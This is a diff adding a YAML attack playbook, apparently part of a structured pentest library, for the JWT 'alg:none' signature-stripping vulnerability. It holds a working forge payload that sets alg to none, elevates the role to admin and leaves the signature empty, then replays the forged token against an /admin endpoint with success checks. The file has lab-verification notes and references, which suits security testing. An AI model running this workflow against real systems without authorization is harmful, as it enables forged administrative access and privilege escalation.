@@ -1,0 +1,104 @@
+schema_version: "1.0.0"
+id: jwt-alg-none
+title: "JWT alg:none signature stripping"
+summary: >
+  If the server trusts the token's own `alg` header, re-signing a JWT with
+  `alg: none` (and an empty signature) lets an attacker forge arbitrary claims,
+  typically escalating a low-privilege session to an administrative one.
+category: web-appsec
+tags: [jwt, auth, access-control]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: Applies when the app authenticates with a JWT whose alg is attacker-influenceable.
+  required_signals:
+    - auth.jwt.present
+    - auth.jwt.header.alg_rs256
+    - auth.jwt.verification.alg_from_header
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+    description: Base URL of the target application.
+  - name: original_jwt
+    type: token
+    description: A valid low-privilege JWT captured from an authenticated session.
+  - name: forged_jwt
+    type: token
+    description: The re-forged alg:none token with elevated claims.
+
+workflow_start: capture-token
+steps:
+  - id: capture-token
+    intent: Authenticate as a normal user and capture the issued JWT.
+    impact: read_only
+    captures:
+      - name: original_jwt
+        from: response.header.authorization
+        description: Bearer token from the login response.
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "set-cookie|authorization: *bearer"
+        confidence: high
+    pivots:
+      on_success: [forge-token]
+
+  - id: forge-token
+    intent: >
+      Decode original_jwt, set header alg to "none", elevate a claim
+      (e.g. role=admin / isAdmin=true), and re-encode with an empty signature.
+    impact: state_changing
+    consumes: [original_jwt]
+    payloads:
+      - '{{forged_jwt}} = base64url({"alg":"none","typ":"JWT"}) + "." + base64url(mutate(decode({{original_jwt}}).payload, role="admin")) + "."'
+    captures:
+      - name: forged_jwt
+        from: derived
+        description: base64url(header).base64url(payload). (trailing dot, empty sig)
+    pivots:
+      on_success: [replay-forged]
+
+  - id: replay-forged
+    intent: Replay forged_jwt against an admin-only endpoint.
+    impact: state_changing
+    consumes: [forged_jwt]
+    payloads:
+      - "GET {{TARGET_URL}}/admin  Authorization: Bearer {{forged_jwt}}"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "admin|dashboard|users"
+        confidence: high
+        note: A 401/403 here means the server verifies the signature correctly — not vulnerable.
+    pivots:
+      on_success: [confirm]
+      on_failure: [done-negative]
+
+  - id: confirm
+    intent: Confirm privileged capability (read an admin-only resource).
+    impact: read_only
+    pivots:
+      on_completion: [done-positive]
+
+  - id: done-positive
+    intent: Terminal — vulnerability confirmed.
+    impact: read_only
+
+  - id: done-negative
+    intent: Terminal — server rejects alg:none; not vulnerable via this vector.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: "local: node jsonwebtoken@<8 with algorithms unset"
+  date: "2026-12-05"
+  source: "https://portswigger.net/web-security/jwt"
+
+references:
+  - "https://portswigger.net/web-security/jwt"
+  - "CWE-347: Improper Verification of Cryptographic Signature"
